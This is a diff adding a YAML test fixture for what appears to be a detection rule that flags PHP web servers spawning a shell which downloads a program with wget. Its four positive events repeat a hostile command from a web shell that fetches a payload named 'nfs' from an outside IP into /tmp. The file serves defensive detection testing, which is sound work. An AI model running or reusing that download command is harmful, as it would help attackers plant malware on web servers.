@@ -1,0 +1,54 @@
+evidence:
+  - 'Apache with mod_php, PHP-FPM or php-cgi'
+  - 'starts a shell command that fetches a program with wget'
+positives:
+  - name: PHP-FPM
+    origin: reconstructed
+    event:
+      Image: '/usr/bin/dash'
+      ParentImage: '/usr/sbin/php-fpm8.3'
+      CommandLine: 'sh -c echo PHP2SHELL_CONFIRMED;cd /tmp; wget http://92.118.112.100/nfs'
+      User: 'www-data'
+  - name: Apache on Debian
+    origin: reconstructed
+    event:
+      Image: '/usr/bin/dash'
+      ParentImage: '/usr/sbin/apache2'
+      CommandLine: 'sh -c echo PHP2SHELL_CONFIRMED;cd /tmp; wget http://92.118.112.100/nfs'
+      User: 'www-data'
+  - name: Apache on Red Hat
+    origin: reconstructed
+    event:
+      Image: '/usr/bin/bash'
+      ParentImage: '/usr/sbin/httpd'
+      CommandLine: 'sh -c echo PHP2SHELL_CONFIRMED;cd /tmp; wget http://92.118.112.100/nfs'
+      User: 'www-data'
+  - name: php-cgi
+    origin: reconstructed
+    event:
+      Image: '/bin/sh'
+      ParentImage: '/usr/bin/php-cgi'
+      CommandLine: 'sh -c echo PHP2SHELL_CONFIRMED;cd /tmp; wget http://92.118.112.100/nfs'
+      User: 'www-data'
+negatives:
+  - name: an administrator downloads a file
+    origin: synthetic
+    event:
+      Image: '/usr/bin/bash'
+      ParentImage: '/usr/sbin/sshd'
+      CommandLine: 'bash -c wget https://intranet.example.com/a.tgz'
+      User: 'www-data'
+  - name: the application resizes a picture
+    origin: synthetic
+    event:
+      Image: '/usr/bin/dash'
+      ParentImage: '/usr/sbin/php-fpm8.3'
+      CommandLine: 'sh -c convert in.png out.png'
+      User: 'www-data'
+  - name: the application starts wget without a shell
+    origin: synthetic
+    event:
+      Image: '/usr/bin/wget'
+      ParentImage: '/usr/sbin/php-fpm8.3'
+      CommandLine: 'wget https://intranet.example.com/feed.xml'
+      User: 'www-data'
